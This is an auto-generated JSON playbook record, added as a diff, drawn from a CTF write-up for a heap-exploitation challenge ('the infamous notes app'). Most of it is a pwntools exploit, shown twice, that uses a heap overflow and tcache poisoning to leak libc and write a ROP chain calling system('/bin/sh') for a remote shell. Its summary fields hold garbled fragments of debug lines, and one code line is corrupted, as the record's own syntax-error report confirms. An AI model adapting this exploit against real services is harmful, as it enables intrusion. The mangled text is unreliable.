@@ -1,0 +1,160 @@
+{
+  "id": "norske-nokkelsnikere-nns-ctf-2025-2ae3b1c2ab31",
+  "technique_id": "TECH-AEF223D5C04A4525",
+  "name": "writeup",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Nns CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "io = process() gdb.attach(io,gdbscript=\"\"\" c \"\"\")",
+  "concept": "io = process() gdb.attach(io,gdbscript=\"\"\" c \"\"\")",
+  "objective": "Use the documented writeup script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "writeup",
+    "miscellaneous"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "norske-nokkelsnikere/nns-ctf-2025",
+    "url": "https://github.com/norske-nokkelsnikere/nns-ctf-2025/blob/809215777309f17e658dcace45992410ed3f9883/challenges/community/the-infamous-notes-app/writeup/solve.py",
+    "author": "norske-nokkelsnikere",
+    "license": "not stated",
+    "path": "challenges/community/the-infamous-notes-app/writeup/solve.py",
+    "commit": "809215777309f17e658dcace45992410ed3f9883",
+    "retrieved_at": "2026-11-27T10:24:11.612248+00:00",
+    "content_sha256": "555c53ad3a247aabb1a99b47a04a4e414d3dce4d9b200e0a82ad0cea1af312a4",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "ad3a8eb97305152c75bbae50f28ae4b686da2b11a1dd8fda44a15985111e6e33",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax (<step-2>, line 43)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/norske-nokkelsnikere/nns-ctf-2025/blob/809215777309f17e658dcace45992410ed3f9883/challenges/community/the-infamous-notes-app/writeup/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/norske-nokkelsnikere/nns-ctf-2025/blob/809215777309f17e658dcace45992410ed3f9883/challenges/community/the-infamous-notes-app/writeup/solve.py"
+  ],
+  "source_repository": "norske-nokkelsnikere/nns-ctf-2025",
+  "author": "norske-nokkelsnikere",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:24:11.612286+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "writeup",
+      "miscellaneous"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "io = process() gdb.attach(io,gdbscript=\"\"\" c \"\"\")",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "writeup",
+      "phase": "exploitation",
+      "title": "writeup",
+      "action": "Run the documented writeup script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF(\"./notes\")\nlibc = ELF(\"./libc.so.6\")\n\n# io = process()\nio = remote(\"903cf92f-fc9f-4653-a827-d258ff235bf2.chall.dev.nnsc.tf\", 41337, ssl=True)\n\n# gdb.attach(io,gdbscript=\"\"\"\n# c\n# \"\"\")\n\ndef create(index, size):\n    io.sendlineafter(b\"> \", b\"1\")\n    io.sendline(str(index).encode())\n    io.sendline(str(size).encode())\n\ndef delete(index):\n    io.sendlineafter(b\"> \", b\"2\")\n    io.sendline(str(index).encode())\n\ndef read(index):\n    io.sendlineafter(b\"> \", b\"3\")\n    io.sendline(str(index).encode())\n    io.recvuntil(b\"Content: \")\n    return io.recvline()[:-1]\n\ndef edit(index, content):\n    io.sendlineafter(b\"> \", b\"4\")\n    io.sendline(str(index).encode())\n    io.send(content)\n\n# create chunks, including one on index 16 (vulnerability)\nfor i in range(16):\n    create(i, 248)\ncreate(16, 32)\n\n# Gain UAF on index 2 with overflow\ndelete(2)\nedit(1, b\"a\" * 248 + b\"b\" * 8)\nleak = read(1)\nleak = leak[leak.index(b\"b\" * 8) + 8 :]\nheap = u64(leak.ljust(8, b\"\\0\"))  gain libc leak\nedit(1, b\"a\" * 248 + p64(0x101))\ncreate(2, 248)\nedit(1, b\"a\" * 248 + p64(0x501))\ndelete(2)\n\nedit(1, b\"a\" * 248 + b\"b\" * 8)\nleak = read(1)\nleak = leak[leak.index(b\"b\" * 8) + 8 :]\nlibc.address = u64(leak.ljust(8, b\"\\0\")) - 0x203B20\ninfo(f\"libc @ {hex(libc.address)}\")\nedit(1, b\"a\" * 248 + p64(0x501))\n\n# Pivot libc leak to pie leak and overwrite gNotes -> arb read/write\nfor _ in range(3):\n    create(1, 64)\ncreate(2, 64)\ncreate(3, 64)\ncreate(16, 64)\ndelete(3)\ndelete(2)\nedit(1, b\"a\" * 72 + p64(0x51) + p64((libc.address + 0x2046E0) ^ (heap >> 12)))\ncreate(14, 64)\ncreate(15, 64)  # this one\nretaddr = u64(read(15).ljust(8, b\"\\0\")) - 0x120\ninfo(f\"retaddr @ {hex(retaddr)}\")\n\nfor _ in range(3):\n    create(1, 64)\ncreate(2, 64)\ncreate(3, 64)\ncreate(16, 64)\ndelete(3)\ndelete(2)\nedit(1, b\"a\" * 72 + p64(0x51) + p64((retaddr - 8) ^ (heap >> 12)))\ncreate(14, 64)\ncreate(15, 64)  # this one\nrop = ROP(libc)\nchain = (\n    p64(rop.ret.address) * 2\n    + p64(rop.rdi.address)\n    + p64(next(libc.search(b\"/bin/sh\\0\")))\n    + p64(libc.sym.system)\n)\n# io.interactive()\nedit(15, chain)\nio.clean()\nio.sendline(b\"5\")\n# io.clean()\nsuccess(\"congrats you have shell\")\n\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "io = process() gdb.attach(io,gdbscript=\"\"\" c \"\"\")",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "writeup",
+      "phase": "exploitation",
+      "title": "writeup",
+      "action": "Run the documented writeup script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF(\"./notes\")\nlibc = ELF(\"./libc.so.6\")\n\n# io = process()\nio = remote(\"903cf92f-fc9f-4653-a827-d258ff235bf2.chall.dev.nnsc.tf\", 41337, ssl=True)\n\n# gdb.attach(io,gdbscript=\"\"\"\n# c\n# \"\"\")\n\ndef create(index, size):\n    io.sendlineafter(b\"> \", b\"1\")\n    io.sendline(str(index).encode())\n    io.sendline(str(size).encode())\n\ndef delete(index):\n    io.sendlineafter(b\"> \", b\"2\")\n    io.sendline(str(index).encode())\n\ndef read(index):\n    io.sendlineafter(b\"> \", b\"3\")\n    io.sendline(str(index).encode())\n    io.recvuntil(b\"Content: \")\n    return io.recvline()[:-1]\n\ndef edit(index, content):\n    io.sendlineafter(b\"> \", b\"4\")\n    io.sendline(str(index).encode())\n    io.send(content)\n\n# create chunks, including one on index 16 (vulnerability)\nfor i in range(16):\n    create(i, 248)\ncreate(16, 32)\n\n# Gain UAF on index 2 with overflow\ndelete(2)\nedit(1, b\"a\" * 248 + b\"b\" * 8)\nleak = read(1)\nleak = leak[leak.index(b\"b\" * 8) + 8 :]\nheap = u64(leak.ljust(8, b\"\\0\"))  gain libc leak\nedit(1, b\"a\" * 248 + p64(0x101))\ncreate(2, 248)\nedit(1, b\"a\" * 248 + p64(0x501))\ndelete(2)\n\nedit(1, b\"a\" * 248 + b\"b\" * 8)\nleak = read(1)\nleak = leak[leak.index(b\"b\" * 8) + 8 :]\nlibc.address = u64(leak.ljust(8, b\"\\0\")) - 0x203B20\ninfo(f\"libc @ {hex(libc.address)}\")\nedit(1, b\"a\" * 248 + p64(0x501))\n\n# Pivot libc leak to pie leak and overwrite gNotes -> arb read/write\nfor _ in range(3):\n    create(1, 64)\ncreate(2, 64)\ncreate(3, 64)\ncreate(16, 64)\ndelete(3)\ndelete(2)\nedit(1, b\"a\" * 72 + p64(0x51) + p64((libc.address + 0x2046E0) ^ (heap >> 12)))\ncreate(14, 64)\ncreate(15, 64)  # this one\nretaddr = u64(read(15).ljust(8, b\"\\0\")) - 0x120\ninfo(f\"retaddr @ {hex(retaddr)}\")\n\nfor _ in range(3):\n    create(1, 64)\ncreate(2, 64)\ncreate(3, 64)\ncreate(16, 64)\ndelete(3)\ndelete(2)\nedit(1, b\"a\" * 72 + p64(0x51) + p64((retaddr - 8) ^ (heap >> 12)))\ncreate(14, 64)\ncreate(15, 64)  # this one\nrop = ROP(libc)\nchain = (\n    p64(rop.ret.address) * 2\n    + p64(rop.rdi.address)\n    + p64(next(libc.search(b\"/bin/sh\\0\")))\n    + p64(libc.sym.system)\n)\n# io.interactive()\nedit(15, chain)\nio.clean()\nio.sendline(b\"5\")\n# io.clean()\nsuccess(\"congrats you have shell\")\n\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools",
+    "gdb"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:24:12.859983+00:00",
+  "updated_at": "2026-11-27T10:24:12.860006+00:00"
+}
